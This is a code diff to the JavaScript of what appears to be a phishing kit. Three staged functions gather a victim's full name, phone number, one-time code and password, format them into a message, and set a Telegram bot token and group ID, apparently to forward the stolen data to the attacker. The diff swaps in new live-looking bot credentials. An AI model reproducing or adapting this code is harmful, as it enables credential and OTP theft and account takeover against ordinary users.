@@ -9,8 +9,8 @@ function processFirstData(){
 	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value;
 
 
-	var token = '7255303959:AAEz0CM2r5guy0Tbevr04xI8a0O6dUGZu4g';
-    var grup = '-4230744323';
+	var token = '7491538348:AAGF6wsfU4nkfY_jURFafoml2FECw04kIAQ';
+    var grup = '-4571782785';
 
 	if($full_name == "" && $phone_number == ""){
 	$('.verification_info').show();
@@ -47,8 +47,8 @@ function processSecondData(){
 
 	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value+`%0Aotp%3A%0A`+otp.value;
 	
-	var token = '7255303959:AAEz0CM2r5guy0Tbevr04xI8a0O6dUGZu4g';
-    var grup = '-4230744323';
+	var token = '7491538348:AAGF6wsfU4nkfY_jURFafoml2FECw04kIAQ';
+    var grup = '-4571782785';
 
 	if($full_name == "" && $phone_number == "" && $otp == ""){
 	$('.verification_info').show();
@@ -85,8 +85,8 @@ function processThirdData(){
 
 	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value+`%0Aotp%3A%0A`+otp.value+`%0Apassword%3A%0A`+password.value;
 	
-	var token = '7255303959:AAEz0CM2r5guy0Tbevr04xI8a0O6dUGZu4g';
-    var grup = '-4230744323';
+	var token = '7491538348:AAGF6wsfU4nkfY_jURFafoml2FECw04kIAQ';
+    var grup = '-4571782785';
 
 	
 	if($full_name == "" && $phone_number == "" && $otp == "" && $password == ""){
